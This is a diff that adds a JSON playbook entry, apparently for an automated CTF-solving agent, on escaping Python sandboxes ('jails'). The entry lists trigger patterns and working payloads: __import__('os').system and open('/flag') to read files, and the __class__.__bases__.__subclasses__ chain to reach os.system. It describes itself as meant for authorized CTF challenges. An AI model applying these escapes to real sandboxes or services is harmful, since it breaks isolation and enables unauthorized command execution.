@@ -1,0 +1,38 @@
+{
+  "id": "web-python-jail",
+  "category": "web-command-injection",
+  "title": "Python 沙箱逃逸/代码执行（jail）",
+  "tags": [
+    "web",
+    "python",
+    "jail",
+    "sandbox",
+    "__import__",
+    "__class__",
+    "__subclasses__",
+    "eval",
+    "exec"
+  ],
+  "triggers": [
+    "jail",
+    "sandbox",
+    "__import__",
+    "__class__",
+    "__bases__",
+    "__subclasses__",
+    "eval\\s*\\(",
+    "exec\\s*\\(",
+    "python.*输入"
+  ],
+  "skill": "command-template-injection",
+  "budget": 5,
+  "playbook": [
+    "直接试 `__import__('os').system('cat /flag')`、`open('/flag').read()`、`__import__('subprocess').check_output('id')`",
+    "封 __import__ 时对象链：`().__class__.__bases__[0].__subclasses__()` 找 `os._wrap_close` 拿 `__init__.__globals__['system']`",
+    "封中括号用 `getattr`/`__getattribute__`/`format` 构造字符串",
+    "flag 也可能在环境变量/当前目录文件"
+  ],
+  "status": "curated",
+  "lesson": "Python jail 逃逸就是拿到 `os`/`open`/`subprocess` 的调用；封了直接方式就用对象链 `__class__.__bases__.__subclasses__` 找目标。",
+  "applicability": "授权 CTF 中对应题型时使用。"
+}
